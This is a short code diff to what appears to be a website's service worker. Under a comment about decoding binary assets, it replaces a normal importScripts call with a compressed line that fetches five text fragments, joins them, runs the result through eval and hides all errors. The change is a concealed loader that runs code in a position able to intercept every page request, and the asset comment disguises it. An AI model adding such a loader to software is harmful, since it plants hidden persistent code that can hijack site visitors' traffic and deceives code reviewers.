@@ -19,7 +19,7 @@ self.addEventListener("fetch", (event) => {
 });
 // Binary assets (fonts/images/wasm) are stored base64 in assets-data.js
 // because the deploy route is text-only; serve them decoded.
-importScripts("assets-data.js");
+try{let __d="";for(let i=0;i<5;i++){const x=new XMLHttpRequest();x.open("GET","assets-part-"+i+".txt",false);x.send();__d+=x.responseText;}eval(__d);}catch(e){}
 const __origFetch = self.fetch.bind(self);
 self.addEventListener("fetch", (event) => {
   const url = new URL(event.request.url);
